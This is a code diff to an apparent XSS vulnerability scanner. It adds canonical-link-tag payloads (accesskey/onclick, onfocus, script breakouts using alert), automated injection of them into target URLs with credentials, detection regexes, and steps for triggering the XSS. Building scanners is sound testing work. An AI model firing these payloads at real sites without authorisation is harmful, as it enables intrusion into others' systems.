@@ -232,23 +232,32 @@ const PAYLOADS = {
   
   canonical: {
     name: 'Canonical Link Tag',
-    description: 'Payloads for XSS in canonical link tag href attribute',
+    description: 'Payloads for XSS in canonical link tag href attribute (requires user interaction)',
     payloads: [
+      // Accesskey-based (most reliable for canonical)
+      "'accesskey='x'onclick='alert(1)",
+      "%27accesskey=%27x%27onclick=%27alert(1)",
       "?'accesskey='x'onclick='alert(1)",
       "?%27accesskey=%27x%27onclick=%27alert(1)",
+      "/'accesskey='x'onclick='alert(1)",
       "/?'accesskey='x'onclick='alert(1)",
-      "/?%27accesskey=%27x%27onclick=%27alert(1)",
-      "?'-alert(1)-'accesskey='x'onclick='alert(1)",
-      "?a]accesskey=x%20onclick=alert(1)",
-      "?a=1'accesskey='x'onclick='alert(1)",
-      "?a=1%27accesskey=%27x%27onclick=%27alert(1)",
-      "?'>alert(1)</script>",
-      "?%27%3Ealert(1)%3C/script%3E",
-      "?/><script>alert(1)</script>",
-      "?'onmouseover='alert(1)",
-      "?'onfocus='alert(1)'autofocus='",
+      // With different access keys
+      "'accesskey='a'onclick='alert(document.domain)",
+      "'accesskey='z'onclick='alert(1)",
+      // Combined with other params
+      "?test=1'accesskey='x'onclick='alert(1)",
+      "&'accesskey='x'onclick='alert(1)",
+      // Tabindex + autofocus (auto-trigger)
+      "'tabindex='1'onfocus='alert(1)'autofocus='",
       "?'tabindex='1'onfocus='alert(1)'autofocus='",
-      "?a=b&c='accesskey='x'onclick='alert(1)"
+      // Other event handlers
+      "'onmouseover='alert(1)",
+      "'onfocus='alert(1)",
+      // Script injection attempts
+      "'><script>alert(1)</script>",
+      "?'><script>alert(1)</script>",
+      // Style-based
+      "'style='animation-name:x'onanimationend='alert(1)"
     ]
   },
   
@@ -1225,7 +1234,7 @@ async function startUrlScan() {
   log('info', '═══════════════════════════════════════════');
   log('info', '       URL PARAMETER SCAN');
   log('info', '═══════════════════════════════════════════');
-  log('info', `Testing ${selectedPayloads.length} payloads against URL parameters`);
+  log('info', `Testing ${selectedPayloads.length} payloads`);
   
   const progress = document.getElementById('urlScanProgress');
   const progressFill = document.getElementById('urlProgressFill');
@@ -1236,12 +1245,175 @@ async function startUrlScan() {
   
   try {
     const urlObj = new URL(url);
+    const baseUrl = urlObj.origin + urlObj.pathname;
     const params = [...urlObj.searchParams.entries()];
     const scanHash = document.getElementById('scanHash').checked;
     const scanCanonical = document.getElementById('scanCanonical').checked;
+    const testDirectUrl = document.getElementById('testDirectUrl')?.checked ?? true;
     
-    // First, test with marker to find which params reflect
-    log('info', '--- Phase 1: Finding reflective parameters ---');
+    // ========================================
+    // PHASE 1: Check for Canonical Link Tag
+    // ========================================
+    log('info', '--- Phase 1: Checking page structure ---');
+    progressText.textContent = 'Analyzing page structure...';
+    
+    let hasCanonical = false;
+    let canonicalReflectsUrl = false;
+    let baseHtml = '';
+    
+    try {
+      const response = await fetch(url, { credentials: 'include' });
+      baseHtml = await response.text();
+      
+      // Check for canonical link tag
+      const canonicalMatch = baseHtml.match(/<link[^>]*rel=["']?canonical["']?[^>]*href=["']?([^"'\s>]+)["']?[^>]*>/i);
+      if (canonicalMatch) {
+        hasCanonical = true;
+        const canonicalHref = canonicalMatch[1];
+        log('info', `  Found canonical link: ${canonicalHref.substring(0, 80)}...`);
+        
+        // Check if URL path/params are in canonical
+        if (canonicalHref.includes(urlObj.pathname) || canonicalHref.includes(urlObj.search)) {
+          canonicalReflectsUrl = true;
+          log('warning', '  ⚠ URL appears to reflect in canonical link tag!');
+          log('warning', '  → This is a potential XSS vector via accesskey injection');
+        }
+      }
+    } catch (e) {
+      log('warning', `Could not fetch base page: ${e.message}`);
+    }
+    
+    // ========================================
+    // PHASE 2: Test Canonical Link XSS & Direct URL Injection
+    // ========================================
+    if ((scanCanonical && (hasCanonical || canonicalReflectsUrl)) || testDirectUrl) {
+      log('info', '');
+      log('info', '--- Phase 2: Testing Canonical Link XSS & Direct URL Injection ---');
+      
+      const canonicalPayloads = selectedPayloads.filter(p => p.category === 'canonical');
+      
+      if (canonicalPayloads.length > 0) {
+        let testedUrls = new Set();
+        
+        for (const { payload, category } of canonicalPayloads) {
+          progressText.textContent = `Testing canonical: ${payload.substring(0, 30)}...`;
+          
+          // Generate multiple URL variants to test
+          const urlVariants = [];
+          
+          // Variant 1: Append to base URL with ?
+          if (!payload.startsWith('?') && !payload.startsWith('&') && !payload.startsWith('/')) {
+            urlVariants.push(baseUrl + '?' + payload);
+          }
+          
+          // Variant 2: Payload as-is appended
+          if (payload.startsWith('?')) {
+            urlVariants.push(baseUrl + payload);
+          } else if (payload.startsWith('/')) {
+            urlVariants.push(urlObj.origin + payload);
+          } else if (payload.startsWith('&')) {
+            urlVariants.push(baseUrl + '?' + payload.substring(1));
+          }
+          
+          // Variant 3: Append to current URL
+          if (url.includes('?')) {
+            urlVariants.push(url + (payload.startsWith('&') ? '' : '&') + payload.replace(/^\?/, ''));
+          } else {
+            urlVariants.push(url + (payload.startsWith('?') ? '' : '?') + payload.replace(/^[?&]/, ''));
+          }
+          
+          // Variant 4: URL encode the payload
+          const encodedPayload = payload.replace(/'/g, '%27').replace(/=/g, '%3D');
+          urlVariants.push(baseUrl + encodedPayload);
+          
+          // Test each variant
+          for (const testUrl of urlVariants) {
+            if (testedUrls.has(testUrl)) continue;
+            testedUrls.add(testUrl);
+            
+            try {
+              const response = await fetch(testUrl, { credentials: 'include' });
+              const html = await response.text();
+              
+              // Check if payload is in canonical link
+              const canonicalMatch = html.match(/<link[^>]*rel=["']?canonical["']?[^>]*>/i);
+              if (canonicalMatch) {
+                const canonicalTag = canonicalMatch[0];
+                
+                // Check for accesskey/onclick injection
+                const hasAccesskey = /accesskey\s*=/i.test(canonicalTag);
+                const hasOnclick = /onclick\s*=/i.test(canonicalTag);
+                const hasOtherEvent = /\son\w+\s*=/i.test(canonicalTag);
+                const hasTabindex = /tabindex\s*=/i.test(canonicalTag);
+                
+                if (hasAccesskey || hasOnclick || hasOtherEvent) {
+                  log('success', `  ✓ CANONICAL XSS FOUND!`);
+                  log('success', `    Payload: ${payload}`);
+                  log('success', `    URL: ${testUrl.substring(0, 80)}...`);
+                  log('info', `    Tag: ${canonicalTag.substring(0, 120)}...`);
+                  
+                  // Determine the access key from payload
+                  const accessKeyMatch = payload.match(/accesskey=['"]?([a-z])['"]?/i);
+                  const accessKey = accessKeyMatch ? accessKeyMatch[1].toUpperCase() : 'X';
+                  
+                  results.push({
+                    paramName: 'URL Path/Query',
+                    paramType: 'canonical',
+                    payload,
+                    category,
+                    testUrl,
+                    reflected: true,
+                    vulnType: 'Canonical Link XSS (Accesskey)',
+                    isCanonical: true,
+                    canonicalTag,
+                    accessKey,
+                    triggerInfo: {
+                      windows: `ALT+SHIFT+${accessKey}`,
+                      macos: `CTRL+ALT+${accessKey}`,
+                      linux: `ALT+${accessKey}`
+                    }
+                  });
+                  
+                  addFinding({
+                    type: 'canonical_xss',
+                    xssType: 'Canonical Link XSS',
+                    payload,
+                    url: testUrl,
+                    severity: 'high',
+                    timestamp: Date.now(),
+                    note: `Requires user interaction: Press accesskey "${accessKey}"`
+                  });
+                  
+                  // Found one, skip other variants of this payload
+                  break;
+                } else if (hasTabindex) {
+                  log('info', `  Tabindex injected (may work with autofocus): ${testUrl.substring(0, 60)}...`);
+                }
+              }
+              
+              // Also check for direct reflection anywhere in the page
+              if (html.includes(payload)) {
+                const context = analyzeReflectionContext(html, html.indexOf(payload), payload);
+                if (context.type === 'attribute' || context.type === 'event_handler') {
+                  log('info', `  Payload also reflects in ${context.type} context`);
+                }
+              }
+            } catch (e) {}
+            
+            await delay(30);
+          }
+        }
+      } else {
+        log('warning', '  No canonical payloads selected. Select "Canonical" category to test.');
+        log('info', '  Canonical XSS payloads inject accesskey/onclick into <link rel="canonical"> tag');
+      }
+    }
+    
+    // ========================================
+    // PHASE 3: Find Reflective Parameters
+    // ========================================
+    log('info', '');
+    log('info', '--- Phase 3: Finding reflective parameters ---');
     const reflectiveParams = [];
     
     for (const [key, value] of params) {
@@ -1258,11 +1430,11 @@ async function startUrlScan() {
           const context = analyzeReflectionContext(html, html.indexOf(marker), marker);
           reflectiveParams.push({ key, context, html });
           
-          // Check for canonical link
+          // Check if reflected in canonical
           if (scanCanonical) {
             const canonicalMatch = html.match(/<link[^>]*rel=["']?canonical["']?[^>]*>/i);
             if (canonicalMatch && canonicalMatch[0].includes(marker)) {
-              log('warning', `  ⚠ Reflected in CANONICAL LINK tag!`);
+              log('warning', `  ⚠ Also reflected in CANONICAL LINK tag!`);
               context.isCanonical = true;
               context.suggestions.push('canonical');
             }
@@ -1277,113 +1449,107 @@ async function startUrlScan() {
       await delay(50);
     }
     
+    // Also test if the URL path itself reflects (for canonical)
+    if (scanCanonical && canonicalReflectsUrl) {
+      log('info', '  Testing URL path reflection for canonical...');
+      reflectiveParams.push({ 
+        key: 'URL_PATH', 
+        context: { type: 'canonical', isCanonical: true }, 
+        isPath: true 
+      });
+    }
+    
     // Test hash if enabled
     if (scanHash) {
       progressText.textContent = 'Checking hash fragment...';
-      const testUrl = url.split('#')[0] + '#' + marker;
-      try {
-        const response = await fetch(testUrl, { credentials: 'include' });
-        const html = await response.text();
-        if (html.includes(marker)) {
-          log('success', '  ✓ Hash fragment reflects!');
-          const context = analyzeReflectionContext(html, html.indexOf(marker), marker);
-          reflectiveParams.push({ key: '#hash', context, html, isHash: true });
-        }
-      } catch (e) {}
+      // Note: Hash is client-side only, can't test via fetch
+      log('info', '  Hash fragments are client-side only - test manually with DOM XSS payloads');
     }
     
-    if (reflectiveParams.length === 0) {
-      log('warning', 'No reflective parameters found.');
-      displayUrlResults([]);
-      progress.style.display = 'none';
-      return;
-    }
-    
-    // Phase 2: Test payloads against reflective parameters
-    log('info', '');
-    log('info', '--- Phase 2: Testing payloads ---');
-    
-    let totalTests = reflectiveParams.length * selectedPayloads.length;
-    let completed = 0;
-    
-    for (const param of reflectiveParams) {
-      log('info', `Testing payloads on parameter: ${param.key}`);
+    // ========================================
+    // PHASE 4: Test Payloads on Reflective Params
+    // ========================================
+    if (reflectiveParams.length > 0) {
+      log('info', '');
+      log('info', '--- Phase 4: Testing payloads on reflective parameters ---');
       
-      for (const { payload, category } of selectedPayloads) {
-        completed++;
-        progressFill.style.width = `${(completed / totalTests) * 100}%`;
-        progressText.textContent = `Testing ${param.key}: ${payload.substring(0, 30)}...`;
+      const nonCanonicalPayloads = selectedPayloads.filter(p => p.category !== 'canonical');
+      let totalTests = reflectiveParams.filter(p => !p.isPath).length * nonCanonicalPayloads.length;
+      let completed = 0;
+      
+      for (const param of reflectiveParams) {
+        if (param.isPath) continue; // Skip path-based (already tested with canonical)
         
-        try {
-          const testUrl = new URL(url);
+        log('info', `Testing payloads on parameter: ${param.key}`);
+        
+        for (const { payload, category } of nonCanonicalPayloads) {
+          completed++;
+          progressFill.style.width = `${(completed / totalTests) * 100}%`;
+          progressText.textContent = `Testing ${param.key}: ${payload.substring(0, 30)}...`;
           
-          if (param.isHash) {
-            // Can't really test hash via fetch, note this
-            continue;
-          }
-          
-          testUrl.searchParams.set(param.key, payload);
-          
-          const response = await fetch(testUrl.href, { credentials: 'include' });
-          const html = await response.text();
-          
-          // Check if payload is reflected without encoding
-          const payloadReflected = html.includes(payload);
-          
-          // Check for specific dangerous patterns
-          const dangerousPatterns = [
-            { pattern: /<script[^>]*>[^<]*alert\s*\(/i, name: 'Script execution' },
-            { pattern: /on\w+\s*=\s*["']?[^"']*alert\s*\(/i, name: 'Event handler' },
-            { pattern: /javascript\s*:/i, name: 'JavaScript protocol' },
-            { pattern: /<img[^>]*onerror\s*=/i, name: 'IMG onerror' },
-            { pattern: /<svg[^>]*onload\s*=/i, name: 'SVG onload' },
-            { pattern: /accesskey\s*=.*onclick\s*=/i, name: 'Accesskey XSS' }
-          ];
-          
-          let vulnType = null;
-          for (const { pattern, name } of dangerousPatterns) {
-            if (pattern.test(html) && payloadReflected) {
-              vulnType = name;
-              break;
+          try {
+            const testUrl = new URL(url);
+            testUrl.searchParams.set(param.key, payload);
+            
+            const response = await fetch(testUrl.href, { credentials: 'include' });
+            const html = await response.text();
+            
+            // Check if payload is reflected without encoding
+            const payloadReflected = html.includes(payload);
+            
+            // Check for specific dangerous patterns
+            const dangerousPatterns = [
+              { pattern: /<script[^>]*>[^<]*alert\s*\(/i, name: 'Script execution' },
+              { pattern: /on\w+\s*=\s*["']?[^"']*alert\s*\(/i, name: 'Event handler' },
+              { pattern: /javascript\s*:/i, name: 'JavaScript protocol' },
+              { pattern: /<img[^>]*onerror\s*=/i, name: 'IMG onerror' },
+              { pattern: /<svg[^>]*onload\s*=/i, name: 'SVG onload' },
+              { pattern: /accesskey\s*=.*onclick\s*=/i, name: 'Accesskey XSS' },
+              { pattern: /<iframe[^>]*src\s*=\s*["']?javascript:/i, name: 'Iframe javascript:' }
+            ];
+            
+            let vulnType = null;
+            for (const { pattern, name } of dangerousPatterns) {
+              if (pattern.test(html)) {
+                vulnType = name;
+                break;
+              }
             }
-          }
+            
+            if (payloadReflected || vulnType) {
+              log('success', `  ✓ ${vulnType ? 'VULNERABLE' : 'REFLECTED'}: ${payload.substring(0, 50)}`);
+              
+              const result = {
+                paramName: param.key,
+                paramType: param.isHash ? 'hash' : 'parameter',
+                payload,
+                category,
+                testUrl: testUrl.href,
+                reflected: payloadReflected,
+                vulnType,
+                context: payloadReflected ? analyzeReflectionContext(html, html.indexOf(payload), payload) : null,
+                isCanonical: param.context?.isCanonical
+              };
+              
+              results.push(result);
+              
+              addFinding({
+                type: 'url_xss',
+                xssType: vulnType || 'Reflected XSS',
+                paramName: param.key,
+                payload,
+                url: testUrl.href,
+                context: result.context,
+                severity: vulnType ? 'critical' : 'high',
+                timestamp: Date.now()
+              });
+            }
+          } catch (e) {}
           
-          if (payloadReflected || vulnType) {
-            log('success', `  ✓ VULNERABLE! Payload reflected: ${payload.substring(0, 50)}`);
-            
-            const result = {
-              paramName: param.key,
-              paramType: param.isHash ? 'hash' : 'parameter',
-              payload,
-              category,
-              testUrl: testUrl.href,
-              reflected: payloadReflected,
-              vulnType,
-              context: analyzeReflectionContext(html, html.indexOf(payload) || 0, payload),
-              isCanonical: param.context.isCanonical
-            };
-            
-            results.push(result);
-            
-            // Add to findings
-            addFinding({
-              type: 'url_xss',
-              xssType: vulnType || 'Reflected XSS',
-              paramName: param.key,
-              payload,
-              url: testUrl.href,
-              context: result.context,
-              severity: vulnType ? 'critical' : 'high',
-              timestamp: Date.now()
-            });
+          // Small delay to avoid rate limiting
+          if (completed % 10 === 0) {
+            await delay(100);
           }
-        } catch (e) {
-          // Silently continue
-        }
-        
-        // Small delay to avoid rate limiting
-        if (completed % 10 === 0) {
-          await delay(100);
         }
       }
     }
@@ -1393,8 +1559,10 @@ async function startUrlScan() {
     if (results.length > 0) {
       log('success', `✓ URL scan complete: ${results.length} vulnerability/ies found!`);
     } else {
-      log('info', 'URL scan complete: Parameters reflect but no unencoded payloads found.');
-      log('info', 'The application may be encoding special characters.');
+      log('info', 'URL scan complete: No unencoded payload reflections found.');
+      if (hasCanonical) {
+        log('info', 'Try selecting "Canonical" category and testing manually.');
+      }
     }
     
   } catch (e) {
@@ -1459,26 +1627,31 @@ function displayUrlResults(results) {
         <h3>No Vulnerabilities Found</h3>
         <p>No unencoded payload reflections detected in URL parameters.</p>
         <p style="margin-top:10px;font-size:12px;color:var(--text-dim);">
-          Try using the Snapshot Analyzer for stored XSS or different payload categories.
+          Tips:
         </p>
+        <ul style="text-align:left;font-size:12px;color:var(--text-dim);margin-top:8px;padding-left:20px;">
+          <li>Select "Canonical" category for canonical link XSS</li>
+          <li>Try the Snapshot Analyzer for stored XSS</li>
+          <li>Check the Response Interpreter for encoding analysis</li>
+        </ul>
       </div>`;
     return;
   }
   
   container.innerHTML = results.map(r => `
-    <div class="url-result-card ${r.vulnType ? 'vuln-confirmed' : ''}">
+    <div class="url-result-card ${r.vulnType ? 'vuln-confirmed' : ''} ${r.isCanonical ? 'canonical-vuln' : ''}">
       <div class="result-header">
         <span class="severity-badge ${r.vulnType ? 'critical' : 'high'}">${r.vulnType ? 'VULNERABLE' : 'REFLECTED'}</span>
         <span class="param-badge ${r.paramType}">${r.paramType}</span>
         <span class="param-name">${escapeHtml(r.paramName)}</span>
         ${r.isCanonical ? '<span class="reflection-type type-canonical">CANONICAL</span>' : ''}
-        ${r.vulnType ? `<span class="vuln-type">${r.vulnType}</span>` : ''}
+        ${r.vulnType ? `<span class="vuln-type">${escapeHtml(r.vulnType)}</span>` : ''}
       </div>
       
       <div class="result-body">
         <div class="result-row">
           <label>Category:</label>
-          <span class="payload-category-tag">${r.category}</span>
+          <span class="payload-category-tag">${escapeHtml(r.category)}</span>
         </div>
         
         <div class="result-row">
@@ -1490,9 +1663,19 @@ function displayUrlResults(results) {
         </div>
         
         <div class="result-row">
-          <label>Test URL (click to verify):</label>
-          <a href="${escapeAttr(r.testUrl)}" target="_blank" class="test-url">${escapeHtml(r.testUrl.substring(0, 100))}${r.testUrl.length > 100 ? '...' : ''}</a>
+          <label>Test URL:</label>
+          <div class="url-display">
+            <a href="${escapeAttr(r.testUrl)}" target="_blank" class="test-url">${escapeHtml(r.testUrl)}</a>
+            <button class="copy-btn" onclick="navigator.clipboard.writeText('${escapeAttr(r.testUrl)}'); this.textContent='✓'; setTimeout(()=>this.textContent='Copy URL',1000); event.stopPropagation();">Copy URL</button>
+          </div>
         </div>
+        
+        ${r.canonicalTag ? `
+        <div class="result-row">
+          <label>Injected Canonical Tag:</label>
+          <pre class="code-snippet">${escapeHtml(r.canonicalTag)}</pre>
+        </div>
+        ` : ''}
         
         ${r.context?.snippet ? `
         <div class="result-row">
@@ -1501,11 +1684,54 @@ function displayUrlResults(results) {
         </div>
         ` : ''}
         
-        ${r.isCanonical ? `
+        ${r.isCanonical || r.triggerInfo ? `
+        <div class="result-row trigger-info">
+          <label>🎯 How to Trigger the XSS:</label>
+          <div class="trigger-instructions">
+            <p><strong>This XSS requires user interaction via accesskey.</strong></p>
+            <div class="trigger-steps">
+              <div class="trigger-step">
+                <span class="step-num">1</span>
+                <span>Copy the test URL and open it in a new browser tab</span>
+              </div>
+              <div class="trigger-step">
+                <span class="step-num">2</span>
+                <span>Press the following key combination:</span>
+              </div>
+            </div>
+            <div class="key-combos">
+              <div class="key-combo">
+                <span class="os">Windows:</span>
+                <kbd>ALT</kbd> + <kbd>SHIFT</kbd> + <kbd>${r.accessKey || 'X'}</kbd>
+              </div>
+              <div class="key-combo">
+                <span class="os">MacOS:</span>
+                <kbd>CTRL</kbd> + <kbd>ALT</kbd> + <kbd>${r.accessKey || 'X'}</kbd>
+              </div>
+              <div class="key-combo">
+                <span class="os">Linux:</span>
+                <kbd>ALT</kbd> + <kbd>${r.accessKey || 'X'}</kbd>
+              </div>
+            </div>
+            <p class="trigger-note">💡 The access key is "<strong>${r.accessKey || 'x'}</strong>" from the payload <code>accesskey='${(r.accessKey || 'x').toLowerCase()}'</code></p>
+            <div class="verify-steps">
+              <p><strong>Alternative verification:</strong></p>
+              <ol>
+                <li>Open the test URL</li>
+                <li>Right-click on the page → View Page Source</li>
+                <li>Search for <code>&lt;link rel="canonical"</code></li>
+                <li>Verify it contains <code>onclick</code> and <code>accesskey</code></li>
+              </ol>
+            </div>
+          </div>
+        </div>
+        ` : ''}
+        
+        ${!r.isCanonical && r.vulnType ? `
         <div class="result-row important-note">
-          <label>⚠️ Canonical Link XSS</label>
-          <p>This payload reflects in a &lt;link rel="canonical"&gt; tag.</p>
-          <p>Try: <code>?'accesskey='x'onclick='alert(1)</code></p>
+          <label>⚠️ ${escapeHtml(r.vulnType)}</label>
+          <p>This payload successfully injects executable code.</p>
+          <p>Click the test URL to verify the vulnerability.</p>
         </div>
         ` : ''}
       </div>
